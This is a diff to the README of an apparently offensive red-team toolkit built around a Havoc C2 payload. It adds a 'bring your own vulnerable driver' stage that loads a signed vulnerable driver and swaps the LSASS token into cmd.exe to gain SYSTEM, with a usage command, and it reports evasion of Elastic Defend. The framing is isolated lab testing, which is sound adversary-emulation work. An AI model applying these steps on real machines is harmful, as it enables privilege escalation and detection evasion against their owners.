@@ -55,12 +55,36 @@ endpoint protections enabled) on Windows 11:
   the named pipe; `pivot connect 127.0.0.1 msagent` from the HTTPS session
   connected to the pivot agent (child session) with no Elastic alert.
 
+## BYOVD stage (optional, isolated lab)
+
+`stage1/byovd_agent.py` is an optional BYOVD stage running inside the same signed
+`python.exe` host. It fetches a signed vulnerable driver (tested with APSoft
+PCIScope `PSKD64.SYS` from the real-BYOVD lab), verifies its SHA-256, registers
+and starts it as a kernel service, then runs `loader/pskd.x64.o` in memory via
+`loader/bof_loader.py` to perform a token swap. The service is deleted in the
+cleanup path and the driver file is scheduled for deletion on reboot.
+
+```powershell
+python.exe stage1\byovd_agent.py <driver_url_or_local_path> --target cmd.exe --source lsass.exe
+```
+
+The tested driver binary is not stored in this repository; only the BOF and
+agent code are included. Use only in a disposable snapshot with a target
+`cmd.exe` window already open. See the private `badnuts` lab for driver
+provenance and detection notes.
+
+Lab validation (isolated Windows 10 22H2): the agent fetched/copied the driver,
+verified its SHA-256, created and started `WinSysInfo`, executed `pskd.x64.o`
+via `bof_loader.py`, swapped the LSASS token into the target `cmd.exe`
+(`whoami` -> `nt authority\system`), deleted the service, and scheduled the
+staged driver file for deletion on reboot.
+
 ## Status
 
 - [x] `loader/load_payload.c` + `build_bof.bat` + `loader/bof_loader.py`
 - [x] `stage1/agent.py`
 - [x] Validated against Elastic Defend (Detection mode) with patched Havoc payload
 - [x] HTTPS listener payload (443) and SMB pivot fallback validated against Elastic
+- [x] Optional BYOVD stage (`stage1/byovd_agent.py` + `loader/pskd.x64.o`) in lab
 - [ ] C2 external redirector (Caddy/Nginx) in front of the HTTPS listener
 - [ ] Validation script (Elastic alerts before/after, cleanup)
-- [ ] Optional kernel BYOVD phase (separate repo/module; parked)
